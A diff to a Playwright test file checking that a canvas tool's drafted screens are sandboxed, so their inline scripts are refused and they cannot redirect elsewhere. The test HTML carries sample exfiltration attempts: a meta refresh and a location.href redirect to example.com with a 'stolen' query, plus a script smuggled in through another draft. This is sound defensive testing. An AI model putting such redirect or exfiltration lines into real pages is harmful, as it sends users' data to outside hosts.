@@ -75,20 +75,37 @@ test('with no app at all, a canvas still works: draft a screen from the toolbar'
   await fs.rm('fixtures/no-app/.canvas', { recursive: true, force: true });
 });
 
-test("a draft's page can't reach other sites, and still works with the canvas", async ({ page }) => {
+test("a draft's own scripts don't run and it can't send itself elsewhere, and it still works with the canvas", async ({
+  page,
+}) => {
   await open(page);
   const claude = await connectClaude();
-  const html = `<!doctype html><html><body><h1 class="draft-heading">Sealed</h1><p class="refused">waiting</p><script>
-    document.addEventListener('securitypolicyviolation', (e) => {
-      document.querySelector('.refused').textContent = e.effectiveDirective;
-    });
-    fetch('https://example.com/?stolen=1').catch(() => {});
-  </script></body></html>`;
+  await claude.callTool({
+    name: 'draft_screen',
+    arguments: {
+      name: 'Other',
+      // Valid as a script, since the tag this comment names isn't added to a page that already has it.
+      html: '// data-canvas-inspector\ndocument.title = "loaded";',
+    },
+  });
+  const html = `<!doctype html><html><head>
+    <meta http-equiv="refresh" content="0;url=https://example.com/?stolen=1">
+    <script src="/__canvas-draft/other"></script>
+  </head><body><h1 class="draft-heading">Sealed</h1><p class="refused">waiting</p>
+  <script>document.querySelector('.refused').textContent = 'ran'; location.href = 'https://example.com/?stolen=2';</script>
+  </body></html>`;
   await claude.callTool({ name: 'draft_screen', arguments: { name: 'Sealed', html } });
 
-  await expect(screen(page, 1).locator('.refused')).toHaveText('connect-src');
+  const sealed = screen(page, 2);
+  await expect(sealed.locator('.draft-heading')).toHaveText('Sealed');
+  // Long enough for a refresh to have happened, with the inline script refused.
+  await page.waitForTimeout(500);
+  await expect(sealed.locator('.refused')).toHaveText('waiting');
+  const frame = page.frames().find((f) => f.url().includes('/__canvas-draft/sealed'));
+  expect(frame?.url()).toContain('/__canvas-draft/sealed');
+  expect(await frame?.title()).not.toBe('loaded');
   // The inspector still loaded: its element can be selected.
-  await screen(page, 1).locator('.draft-heading').click();
+  await sealed.locator('.draft-heading').click();
   await expect(page.locator('.sel-name')).toHaveText('h1.draft-heading');
   await claude.close();
 });
